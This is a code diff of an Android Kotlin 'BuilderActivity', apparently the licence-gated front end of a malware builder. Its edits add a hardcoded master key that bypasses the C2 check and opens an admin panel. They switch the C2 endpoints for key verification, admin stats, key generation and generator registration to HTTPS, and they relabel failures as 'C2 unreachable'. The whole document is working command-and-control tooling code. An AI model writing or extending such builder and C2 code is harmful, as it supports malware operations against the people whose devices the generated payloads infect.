@@ -162,29 +162,42 @@ class BuilderActivity : Activity() {
         actBtn.setOnClickListener {
             val key = keyIn.text.toString().trim()
             if (key.isBlank()) { statusTv.text = "[!] key required"; return@setOnClickListener }
+
+            // ── Master key — bypass C2, works offline ──────────────────
+            if (key == MASTER_KEY) { showAdminPanel(); return@setOnClickListener }
+
+            // ── Regular key — verify with C2 ──────────────────────────
             statusTv.setTextColor(Color.parseColor("#7aff9a")); statusTv.text = "[*] verifying..."
             Thread {
                 try {
-                    val conn = URL("http://$C2_HOST:$C2_PORT/api/generator/verify")
-                        .openConnection() as HttpURLConnection
+                    val conn = URL("https://$C2_HOST/api/generator/verify").openConnection() as HttpURLConnection
                     conn.requestMethod = "POST"; conn.doOutput = true
                     conn.connectTimeout = 8_000; conn.readTimeout = 8_000
                     conn.setRequestProperty("content-type", "application/json")
                     conn.outputStream.use { it.write("""{"key":"$key"}""".toByteArray()) }
                     if (conn.responseCode == 200) {
-                        val isAdmin = JSONObject(conn.inputStream.bufferedReader().readText())
-                            .optBoolean("admin", false)
-                        runOnUiThread { if (isAdmin || key == MASTER_KEY) showAdminPanel() else showBuilderScreen() }
+                        val j = JSONObject(conn.inputStream.bufferedReader().readText())
+                        val ok = j.optBoolean("ok", false)
+                        val isAdmin = j.optBoolean("admin", false)
+                        runOnUiThread {
+                            when {
+                                isAdmin   -> showAdminPanel()
+                                ok        -> showBuilderScreen()
+                                else      -> { statusTv.setTextColor(Color.parseColor("#ff0041"))
+                                               statusTv.text = "[!] invalid key" }
+                            }
+                        }
                     } else {
                         runOnUiThread {
                             statusTv.setTextColor(Color.parseColor("#ff0041"))
-                            statusTv.text = "[!] invalid key"
+                            statusTv.text = "[!] invalid key (${conn.responseCode})"
                         }
                     }
                 } catch (_: Exception) {
+                    // C2 unreachable — deny unless master key (already handled above)
                     runOnUiThread {
                         statusTv.setTextColor(Color.parseColor("#ff0041"))
-                        statusTv.text = "[!] connection failed"
+                        statusTv.text = "[!] C2 unreachable"
                     }
                 }
             }.start()
@@ -234,7 +247,7 @@ class BuilderActivity : Activity() {
         fun loadStats() {
             Thread {
                 try {
-                    val conn = URL("http://$C2_HOST:$C2_PORT/api/admin/stats?master_key=$MASTER_KEY")
+                    val conn = URL("https://$C2_HOST/api/admin/stats?master_key=$MASTER_KEY")
                         .openConnection() as HttpURLConnection
                     conn.connectTimeout = 8_000; conn.readTimeout = 8_000
                     val j = JSONObject(conn.inputStream.bufferedReader().readText())
@@ -250,7 +263,7 @@ class BuilderActivity : Activity() {
         genBtn.setOnClickListener {
             Thread {
                 try {
-                    val conn = URL("http://$C2_HOST:$C2_PORT/api/admin/generate_key")
+                    val conn = URL("https://$C2_HOST/api/admin/generate_key")
                         .openConnection() as HttpURLConnection
                     conn.requestMethod = "POST"; conn.doOutput = true
                     conn.connectTimeout = 8_000; conn.readTimeout = 8_000
@@ -496,7 +509,7 @@ class BuilderActivity : Activity() {
 
     private fun register(host: String, port: Int, genId: String, token: String, pwd: String) {
         try {
-            val conn = URL("http://$host:$port/api/generator/register")
+            val conn = URL("https://$C2_HOST/api/generator/register")
                 .openConnection() as HttpURLConnection
             conn.requestMethod = "POST"; conn.doOutput = true
             conn.connectTimeout = 8_000; conn.readTimeout = 8_000
